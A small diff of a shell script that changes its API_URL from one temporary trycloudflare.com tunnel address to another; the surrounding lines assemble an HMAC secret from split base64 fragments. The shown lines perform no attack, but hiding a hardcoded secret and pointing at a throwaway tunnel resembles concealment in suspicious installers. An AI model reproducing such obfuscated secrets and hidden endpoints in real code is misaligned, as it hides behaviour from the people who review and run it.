@@ -19,7 +19,7 @@ _H1="NWU1NDhjNWUyMGRkNzJlNDMwZGNjNjEw"
 _H2="Y2UwMjAzMjU5OGU4NzE3MTJiYzM4OTUy"
 _H3="NmQ1MDNhOGQxYzlmNDE0ZQ=="
 HMAC_SECRET="$(printf '%s' "${_H1}${_H2}${_H3}" | base64 -d 2>/dev/null)"
-API_URL="https://clinic-receives-explain-settled.trycloudflare.com"
+API_URL="https://generating-flags-affects-vehicle.trycloudflare.com"
 
 clear
 echo ""
